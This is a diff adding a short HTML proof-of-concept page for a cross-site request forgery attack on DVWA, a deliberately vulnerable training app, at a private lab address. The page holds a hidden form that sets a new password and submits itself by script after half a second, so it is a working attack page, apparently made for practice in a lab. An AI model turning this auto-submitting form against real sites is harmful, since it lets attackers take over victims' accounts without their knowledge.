@@ -1,0 +1,21 @@
+<!doctype html>
+<html>
+  <head><meta charset="utf-8"><title>DVWA CSRF PoC</title></head>
+  <body>
+    <form id="csrfForm" action="http://10.10.71.66/dvwa/vulnerabilities/csrf/" method="get">
+      <!-- match exact field names from the real form -->
+      <input type="hidden" name="password_new" value="newpass123">
+      <input type="hidden" name="password_conf" value="newpass123">
+      <!-- include the submit control name expected by the app -->
+      <input type="hidden" name="Change" value="Change">
+    </form>
+
+    <p>Auto-submitting CSRF PoC… (will send request to DVWA in the same browser session)</p>
+
+    <script>
+      // auto-submit after a short delay for observation
+      setTimeout(function(){ document.getElementById('csrfForm').submit(); }, 500);
+    </script>
+  </body>
+</html>
+
